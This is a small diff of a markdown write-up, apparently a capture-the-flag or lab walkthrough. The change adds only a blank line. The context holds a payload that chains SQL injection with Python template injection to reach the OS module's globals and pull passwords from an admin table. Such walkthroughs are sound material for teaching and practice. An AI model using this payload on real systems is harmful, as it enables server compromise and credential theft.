@@ -191,6 +191,7 @@ lets confirm that
 ![alt text](image-21.png)
 
 From there we can list everything inside the OS module with the following payload
+
 **payload :**
 
 `?id=1 UNION SELECT "{{ [].__class__.mro()[-1].__subclasses__()[141].__init__.__globals__.keys() }}", password FROM adminDBtable`
